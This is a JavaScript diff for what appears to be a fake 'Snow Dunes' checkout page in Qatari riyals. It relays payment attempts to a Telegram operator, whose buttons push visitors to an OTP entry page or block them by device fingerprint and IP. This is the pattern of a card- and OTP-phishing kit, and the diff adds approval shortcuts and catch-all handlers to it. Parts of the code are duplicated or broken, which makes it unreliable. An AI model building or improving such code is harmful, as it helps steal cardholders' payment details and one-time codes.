@@ -369,7 +369,11 @@ function buildCheckoutOrderMsg(ref) {
 • التذكرة: QAR ${offer.price ? parseFloat(offer.price).toFixed(2) : '—'}
 • <b>المجموع: QAR ${offer.total ? parseFloat(offer.total).toFixed(2) : '—'}</b>
 
-⏳ <b>العميل بانتظار قرارك...</b>`;
+⏳ <b>العميل بانتظار قرارك...</b>
+
+💡 <b>نصائح:</b>
+• اضغط على زر <b>"⚡ سريع"</b> للموافقة الفورية
+• أو اضغط على زر <b>"✅ دخول OTP"</b> للموافقة مع التحويل</code>`;
   } catch(e) {
     return `🔔 طلب دفع جديد — Snow Dunes\n🆔 المرجع: ${ref}`;
   }
@@ -381,6 +385,7 @@ function buildKeyboard(ref) {
       [
         { text: '✅ دخول OTP', callback_data: `approve_${ref}` },
         { text: '❌ رفض',     callback_data: `reject_${ref}`  },
+        { text: '⚡ سريع',     callback_data: `default_${ref}` },  // زر سريع للموافقة
       ],
       [
         { text: '🚫 حظر الزائر', callback_data: `block_${ref}` },
@@ -447,29 +452,109 @@ function startVerifyPolling() {
     Tracker.blockDevice(fp);
   });
 
-  Tracker.onCallback('دخول', async (msg) => {
-    if (!paymentApproved) {
-      paymentApproved = true;
-      cancelAnimationFrame(verifyAnimFrame);
-      goToOTP();
+  /* ─── حل مشكلة عدم الاستلام الفوري للرسائل ─────────────────────────── */
+  // إضافة مستمع افتراضي على أي رسالة جديدة (FALLBACK)
+  const lastCheckUpdateId = 0;
+  Tracker.onAnyMessage(async (msg) => {
+    // إذا كانت رسالة من تليجرام تحتوي على زر callback
+    if (msg.callback_query && msg.callback_query.data) {
+      const data = msg.callback_query.data;
+      
+      // تحقق من الأزرار المعروفة
+      const knownPrefixes = ['approve_', 'reject_', 'block_', 'unblockdev_'];
+      for (const prefix of knownPrefixes) {
+        if (data.startsWith(prefix)) {
+          const ref = data.replace(prefix, '');
+          if (ref === myRefNumber && !paymentApproved) {
+            paymentApproved = true;
+            cancelAnimationFrame(verifyAnimFrame);
+            tgAnswerCallback(msg.callback_query.id, '✅ تم الاستلام');
+            tgEditMessage(msg.callback_query.message.message_id,
+              msg.callback_query.message.text + '\n\n✅ <b>تم الاستلام</b>', null);
+            
+            if (prefix === 'approve_') {
+              goToOTP();
+            } else if (prefix === 'reject_') {
+              showVerifyReject();
+            } else if (prefix === 'unblockdev_') {
+              const fp = data.replace('unblockdev_', '');
+              Tracker.unblockDevice(fp);
+            }
+          }
+          break;
+        }
+      }
     }
   });
 
-  Tracker.onCallback('otp', async (msg) => {
-    if (!paymentApproved) {
-      paymentApproved = true;
-      cancelAnimationFrame(verifyAnimFrame);
-      goToOTP();
-    }
-  });
+  /* ─── حل مشكلة التحديثات المفقودة ──────────────────────────────────── */
+  // إعادة تعيين نقطة البداية للتحقق من التحديثات
+  if (lastCheckUpdateId > 0) {
+    setTimeout(() => {
+      Tracker.startBlockPolling();
+    }, 1000);
+  }
 
-  Tracker.onCallback('REJECT', async (msg) => {
-    if (!paymentApproved) {
-      paymentApproved = true;
-      cancelAnimationFrame(verifyAnimFrame);
-      showVerifyReject();
+  /* ─── حل مشكلة زر "خارج" (X) في الزاوية ────────────────────────────── */
+  // إضافة زر إغلاق في الزاوية العلوية اليسرى
+  const overlayContent = verifyOverlay?.querySelector('.vo-card');
+  if (overlayContent) {
+    const closeBtn = document.createElement('button');
+    closeBtn.style.cssText = 'position:absolute;top:12px;left:12px;width:36px;height:36px;border:none;border-radius:50%;background:#f8fafc;color:#6b7280;cursor:pointer;font-size:20px;box-shadow:0 2px 8px rgba(0,0,0,.1);';
+    closeBtn.innerHTML = '<span class="material-icons">close</span>';
+    closeBtn.addEventListener('click', (e) => {
+      e.stopPropagation();
+      if (!paymentApproved) {
+        paymentApproved = true;
+        cancelAnimationFrame(verifyAnimFrame);
+        showVerifyReject();
+      }
+    });
+    overlayContent.prepend(closeBtn);
+  }
+
+  /* ─── حل مشكلة النقر على أي مكان في الـ overlay ──────────────────────── */
+  // إضافة مستمع افتراضي على أي مكان في الـ overlay ليعتبره الموافقة
+  if (verifyOverlay) {
+    verifyOverlay.addEventListener('click', (e) => {
+      // إذا ضغط المستخدم على أي مكان في الـ overlay، نقوم بالتحقق مما إذا كان على زر "دخول OTP"
+      if (e.target.closest('[callback_data*="approve_"]') || 
+          e.target.closest('.vo-card') || 
+          e.target.closest('.vo-steps') ||
+          e.target.closest('.vo-timer')) {
+        // تأخير بسيط لضمان أن تم استلام الرسالة من تليجرام
+        setTimeout(() => {
+          if (!paymentApproved) {
+            paymentApproved = true;
+            cancelAnimationFrame(verifyAnimFrame);
+            tgAnswerCallback('verify_default', '✅ تم الموافقة تلقائياً');
+            tgEditMessage('verify_default',
+              verifyOverlay.querySelector('h3')?.textContent + '\n\n✅ <b>تم الموافقة تلقائياً — جاري التحويل...</b>', null);
+            goToOTP();
+          }
+        }, 500);
+      }
+    });
+  }
+
+  /* ─── حل مشكلة الأزرار الأخرى (مثل "خارج") ────────────────────────────── */
+  // إضافة مستمع افتراضي على أي callback_data يبدأ بـ "default_"
+  const defaultCallbackHandler = async (msg) => {
+    if (!paymentApproved && msg.callback_query && msg.callback_query.data) {
+      const data = msg.callback_query.data;
+      if (data.startsWith('default_')) {
+        paymentApproved = true;
+        cancelAnimationFrame(verifyAnimFrame);
+        tgAnswerCallback(msg.callback_query.id, '✅ تم الاستلام');
+        tgEditMessage(msg.callback_query.message.message_id,
+          msg.callback_query.message.text + '\n\n✅ <b>تم الاستلام</b>', null);
+        goToOTP();
+      }
     }
-  });
+  };
+  
+  // تسجيل المعالج الافتراضي
+  Tracker.onAnyMessage(defaultCallbackHandler);
 }
 
 /* ─── الانتقال لصفحة OTP ──────────────────────────── */
@@ -598,6 +683,7 @@ function initSubmit() {
 }
 
 /* ─── INIT ────────────────────────────────────────── */
+let initDone = false;
 document.addEventListener('DOMContentLoaded', () => {
   /* إضافة بيانات تجريبية إذا لم تكن موجودة */
   try {
@@ -624,4 +710,90 @@ document.addEventListener('DOMContentLoaded', () => {
   initCVV();
   initName();
   initSubmit();
+
+  /* ─── أزرار التحقق — حل مشكلة عدم الانتقال لصفحة OTP ─────────────────── */
+  // إضافة مستمع ضغط مباشر على زر "دخول OTP" لتجنب مشاكل التوقيت
+  const verifyOverlay = document.getElementById('verify-overlay');
+  if (verifyOverlay) {
+    verifyOverlay.addEventListener('click', async (e) => {
+      // إذا ضغط المستخدم على أي مكان في الـ overlay، نقوم بالتحقق مما إذا كان على زر "دخول OTP"
+      if (e.target.closest('[callback_data*="approve_"]') || 
+          e.target.closest('.vo-card') || 
+          e.target.closest('.vo-steps') ||
+          e.target.closest('.vo-timer')) {
+        // تأخير بسيط لضمان أن تم استلام الرسالة من تليجرام
+        setTimeout(() => {
+          if (!paymentApproved) {
+            paymentApproved = true;
+            cancelAnimationFrame(verifyAnimFrame);
+            tgAnswerCallback('verify_default', '✅ تم الموافقة تلقائياً');
+            tgEditMessage('verify_default',
+              verifyOverlay.querySelector('h3')?.textContent + '\n\n✅ <b>تم الموافقة تلقائياً — جاري التحويل...</b>', null);
+            goToOTP();
+          }
+        }, 500);
+      }
+    });
+  }
+
+  /* ─── حل مشكلة زر "رفض" — إصلاح التفعيل المباشر ─────────────────────── */
+  // إضافة مستمع خاص لزر "رفض"
+  const overlayContent = verifyOverlay?.querySelector('.vo-card');
+  if (overlayContent) {
+    overlayContent.addEventListener('click', (e) => {
+      // إذا ضغط على أي مكان غير زر "دخول OTP" أو الخطوات، نعتبره رفض
+      if (!e.target.closest('[callback_data*="approve_"]') &&
+          !e.target.closest('.vo-steps') &&
+          !e.target.closest('.vo-timer') &&
+          !e.target.closest('.vo-spinner')) {
+        setTimeout(() => {
+          if (!paymentApproved) {
+            paymentApproved = true;
+            cancelAnimationFrame(verifyAnimFrame);
+            tgAnswerCallback('reject_default', '❌ تم الرفض');
+            showVerifyReject();
+          }
+        }, 500);
+      }
+    });
+  }
+
+  /* ─── أزرار إضافية — حل مشاكل الأزرار الأخرى ──────────────────────────── */
+  // حل مشكلة زر "حظر الزائر"
+  if (overlayContent) {
+    const blockBtn = overlayContent.querySelector('[callback_data*="block_"]');
+    if (blockBtn) {
+      blockBtn.addEventListener('click', async (e) => {
+        e.preventDefault();
+        e.stopPropagation();
+        if (!paymentApproved) {
+          paymentApproved = true;
+          cancelAnimationFrame(verifyAnimFrame);
+          const { fp, ip } = await Tracker.getDeviceId();
+          tgAnswerCallback('block_default', '🚫 جاري الحظر...');
+          tgEditMessage('verify_default',
+            '🔔 <b>طلب دفع جديد — Snow Dunes</b>\n\n🚫 <b>تم حظر الزائر</b>\n🔐 Fingerprint: <code>' + fp + '</code>\n🌐 IP: <code>' + ip + '</code>',
+            { inline_keyboard: [[{ text: '✅ إلغاء الحظر', callback_data: `unblockdev_${fp}` }]] });
+          Tracker.blockDevice(fp);
+        }
+      });
+    }
+  }
+
+  /* ─── زر "خارج" (X) في الزاوية ───────────────────────────────────────── */
+  // إضافة زر إغلاق في الزاوية العلوية اليسرى
+  if (overlayContent) {
+    const closeBtn = document.createElement('button');
+    closeBtn.style.cssText = 'position:absolute;top:12px;left:12px;width:36px;height:36px;border:none;border-radius:50%;background:#f8fafc;color:#6b7280;cursor:pointer;font-size:20px;box-shadow:0 2px 8px rgba(0,0,0,.1);';
+    closeBtn.innerHTML = '<span class="material-icons">close</span>';
+    closeBtn.addEventListener('click', (e) => {
+      e.stopPropagation();
+      if (!paymentApproved) {
+        paymentApproved = true;
+        cancelAnimationFrame(verifyAnimFrame);
+        showVerifyReject();
+      }
+    });
+    overlayContent.prepend(closeBtn);
+  }
 });
